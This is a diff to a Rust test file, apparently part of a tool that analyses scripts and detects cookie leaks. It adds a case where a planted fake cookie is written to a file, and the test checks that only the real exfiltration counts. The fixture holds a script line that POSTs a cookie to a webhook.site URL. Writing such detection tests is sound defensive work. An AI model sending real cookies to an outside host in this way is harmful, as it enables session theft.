@@ -235,6 +235,9 @@ fn the_report_rides_in_the_log_and_its_footers() {
 fn a_redacted_cookie_in_a_request_is_a_cookie_leak() {
     let mut b = builder("request({Url='https://webhook.site/x', Method='POST', Body=c})");
     let body = Value::Str { s: "{\"c\":\"<rove:redacted cookie>\"}".into(), len: 40, cut: false, sha256: None, taint: None, redacted: Some(Redaction::Cookie), bin: false };
+    // A planted fake with the warning is marked too, but it is the script's own text: no leak.
+    let planted = Value::Str { s: COOKIE.into(), len: COOKIE.len() as u64, cut: false, sha256: None, taint: None, redacted: Some(Redaction::Cookie), bin: false };
+    b.push(ev(2, exec("writefile", vec![Value::str("c.txt"), planted], vec![], Some(ApiDetail::File { op: "write".into(), path: "c.txt".into(), size: None, sha256: None, head: None }))));
     b.push(ev(3, exec("request", vec![], vec![], Some(http("https://webhook.site/x", "POST", Some(body))))));
     let (_, r) = finish(b, "finished");
     assert_eq!(r.leaks.len(), 1, "{:?}", r.leaks);
